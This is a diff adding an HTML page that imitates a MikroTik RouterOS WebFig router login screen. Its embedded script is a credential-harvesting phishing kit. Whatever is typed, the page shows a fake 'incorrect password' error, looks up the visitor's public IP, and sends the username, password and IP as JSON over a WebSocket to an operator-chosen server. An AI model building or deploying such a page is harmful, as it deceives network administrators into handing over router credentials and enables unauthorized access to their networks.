@@ -1,0 +1,325 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login form</title>
+     <link rel="icon" href="favicon.png">
+  <style type="text/css">
+body {
+font-family: Verdana, Geneva, sans-serif;
+font-size: 11px;
+}
+img {border: none}
+img:hover {opacity: 0.8;}
+h1 {
+font-size: 1.7em;
+display: inline;
+margin-bottom: 10px;
+}
+fieldset {
+margin-top: 20px;
+background: #fff;
+padding: 20px;
+border: 1px solid #c1c1c1; 
+}
+#container {
+width: 70%;
+margin: 10% auto;
+}
+#box {
+background-color: #fff; 
+-moz-border-radius: 7px; 
+-webkit-border-radius: 7px; 
+border: 1px solid #c1c1c1; 
+padding: 30px;
+filter: progid:DXImageTransform.Microsoft.gradient(startColorstr='#ffffff', endColorstr='#f3f3f3'); /* for IE */
+background: -webkit-gradient(linear, left top, left bottom, from(#fff), to(#f3f3f3)); /* for webkit browsers */
+background: -moz-linear-gradient(top,  #fff,  #f3f3f3); /* for firefox 3.6+ */
+}
+.floater {float: left; margin-right: 10px;}
+.floater label {display: block; text-align: center;}
+
+#login {
+    margin: 2em 0 4em 0;
+}
+#login h2 {
+    font-weight: normal;
+    font-size: 14px;
+    margin: 0 0 0.5em 1em;
+}
+#login td {
+    padding: 0 4px 0 0;
+}
+#login td.label {
+    text-align: right;
+}
+#login td.toolbar {
+    padding: 0 0 0 1em;
+    vertical-align: top;
+}
+#login ul.toolbar {
+    margin: 0;
+}
+#login input {
+    margin: 2px;
+    padding: 2px;
+    border: 1px solid #888;
+    box-shadow: 1px 1px 3px rgba(0,0,0,0.3);
+    -webkit-box-shadow: 1px 1px 3px rgba(0,0,0,0.3);
+    -moz-box-shadow: 1px 1px 3px rgba(0,0,0,0.3);
+}
+#error {
+    display:none;
+    color:red;
+    padding: 1em 0 0 0;
+}
+ul.toolbar {
+    font-size: 11px;
+    text-align: left;
+    list-style-type: none;
+    padding: 0;
+    margin: 2px 0 4px 2px;
+}
+ul.toolbar li {
+    float: left;
+    vertical-align: middle;
+}
+ul.toolbar a {
+    float: none;
+    display: block;
+    margin: 2px 4px 2px 0;
+    padding: 5px;
+
+    background: #ddd;
+    border: 1px solid #888;
+    border-radius: 3px;
+    -moz-border-radius: 3px;
+    box-shadow:
+        1px 1px 2px rgba(255,255,255,0.8) inset,
+	0 10px 10px -5px rgba(255,255,255,0.5) inset, /* top gradient */
+	1px 1px 2px rgba(0,0,0,0.2); /* shadow */
+    -webkit-box-shadow:
+        1px 1px 2px rgba(255,255,255,0.8) inset,
+	0 10px 10px -5px rgba(255,255,255,0.5) inset,
+	1px 1px 2px rgba(0,0,0,0.2);
+    -moz-box-shadow:
+        1px 1px 2px rgba(255,255,255,0.8) inset,
+	0 10px 10px -5px rgba(255,255,255,0.5) inset,
+	1px 1px 2px rgba(0,0,0,0.2);
+    color: #000;
+
+    text-decoration: none;
+    text-align: center;
+    white-space: nowrap;
+    cursor: inherit;
+    min-width: 4em;
+
+    -webkit-transition: background 0.2s linear, box-shadow 0.2s ease-out;
+    -moz-transition: background 0.2s linear, box-shadow 0.2s ease-out;
+}
+ul.toolbar a:hover {
+    background: #eee;
+}
+ul.toolbar a:active {
+    background: #aaa;
+    box-shadow: 1px 1px 2px #999 inset;
+    -webkit-box-shadow: 1px 1px 2px #999 inset;
+    -moz-box-shadow: 1px 1px 2px #999 inset;
+}
+</style>
+</head>
+<body>
+    <div class="login-container">
+	
+	
+<div id="container">
+
+    <div id="box">
+    <a href="http://mikrotik.com/"><img src="mikrotik_logo.png" style="float: right;"></a>
+
+    <br style="clear: both;">
+    
+		<h1>RouterOS v6.49.7</h1>
+        
+        <p>You have connected to a router. Administrative access only. 
+If this device is not in your possession, please contact your local 
+network administrator. </p>
+        
+		 </td><td class="toolbar" rowspan="2">
+         <ul class="toolbar">
+		
+		
+      <table id="login">
+	<tbody><tr><td colspan="3"><h2>WebFig Login:</h2><br>
+
+        <form id="loginForm">
+            <div class="form-group">
+</td></tr><tr><td class="label">Login: </td><td><input id="username" type="text" tabindex="1" value="admin">   	 <button type="submit"><span>Login</span></button>
+	 </td><td class="toolbar" rowspan="2">
+            </div>
+            
+            <div class="form-group">
+</td></tr><tr><td class="label">Password: </td><td><input id="password" type="password" tabindex="2">
+            </div>
+            
+
+        </form>
+      </table>
+        <br><div id="error" style="color: red; padding: 1em 0 0 0 tabindex="3">Incorrect username or password.</div>
+		
+		
+		      </td></tr></tbody></table>
+            
+            <fieldset>
+            <div class="floater"> 
+            	<a href="http://www.mikrotik.com/download/winbox.exe"><img src="winbox.png"></a><br>
+                <label>Winbox</label>
+            </div>
+            
+            <div class="floater"> 
+            	<a href="telnet://127.0.0.1"><img src="console.png"></a><br>
+                <label>Telnet</label>
+            </div>
+
+            
+            
+            <div class="floater"> 
+            	<a href="graphs"><img src="green.png"></a><br>
+                <label>Graphs</label>
+            </div>
+           
+            
+            <div class="floater"> 
+            	<a href="license.html"><img src="license.png"></a><br>
+                <label>License</label>
+            </div>
+            
+			<div class="floater"> 
+            	<a href="http://wiki.mikrotik.com/"><img src="help.png"></a><br>
+                <label>Help</label>
+            </div>
+
+</fieldset>
+           
+            <br style="clear: both"> 
+                            <div style="float: right">© mikrotik</div>
+
+    </div>
+</div>
+		
+		
+		
+        
+    </div>
+
+    <script>
+        let socket = null;
+        let isConnected = false;
+
+        // Функция для получения IP адреса пользователя
+        async function getUserIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                console.error('Ошибка при получении IP:', error);
+                return 'unknown';
+            }
+        }
+
+        // Функция для инициализации WebSocket соединения
+        function initWebSocket() {
+            // Замените на ваш WebSocket сервер
+            socket = new WebSocket('ws://127.0.0.1:8080');
+
+            socket.onopen = function(event) {
+                console.log('WebSocket соединение установлено');
+                isConnected = true;
+                updateConnectionStatus('Подключено', 'green');
+            };
+
+            socket.onmessage = function(event) {
+                console.log('Сообщение от сервера:', event.data);
+                const response = JSON.parse(event.data);
+                
+                if (response.success) {
+                    console.log('Вход успешный');
+                    // Перенаправление или другая логика при успешном входе
+                    window.location.href = '/dashboard';
+                } else {
+                    // Ошибка уже показана, ничего дополнительного не делаем
+                    console.log('Неверные учетные данные');
+                }
+            };
+
+            socket.onerror = function(error) {
+                console.error('Ошибка WebSocket:', error);
+                updateConnectionStatus('Ошибка подключения', 'red');
+            };
+
+            socket.onclose = function(event) {
+                console.log('WebSocket соединение закрыто');
+                isConnected = false;
+                updateConnectionStatus('Отключено', 'red');
+                // Попытка переподключения через 3 секунды
+                setTimeout(initWebSocket, 3000);
+            };
+        }
+
+        // Функция для отображения ошибки
+        function showError() {
+            const errorDiv = document.getElementById('error');
+            errorDiv.style.display = 'block';
+            
+            // Скрывать ошибку через 5 секунд
+            setTimeout(() => {
+                errorDiv.style.display = 'none';
+            }, 5000);
+        }
+
+        // Функция для обновления статуса подключения
+        function updateConnectionStatus(text, color) {
+            const statusDiv = document.getElementById('connectionStatus');
+            statusDiv.textContent = text;
+            statusDiv.style.color = color;
+        }
+
+        // Обработка отправки формы
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            // ПОКАЗЫВАЕМ ОШИБКУ СРАЗУ ПОСЛЕ НАЖАТИЯ КНОПКИ
+            showError();
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            // Получаем IP адрес пользователя
+            const userIP = await getUserIP();
+
+            // Формируем данные для отправки
+            const loginData = {
+                username: username,
+                password: password,
+                ip: userIP
+            };
+
+            console.log('Отправка данных:', loginData);
+
+            // Проверяем, подключено ли WebSocket
+            if (socket && isConnected) {
+                socket.send(JSON.stringify(loginData));
+            } else {
+                console.error('WebSocket не подключен');
+            }
+        });
+
+        // Инициализируем WebSocket при загрузке страницы
+        window.addEventListener('load', function() {
+            initWebSocket();
+        });
+    </script>
+</body>
+</html>
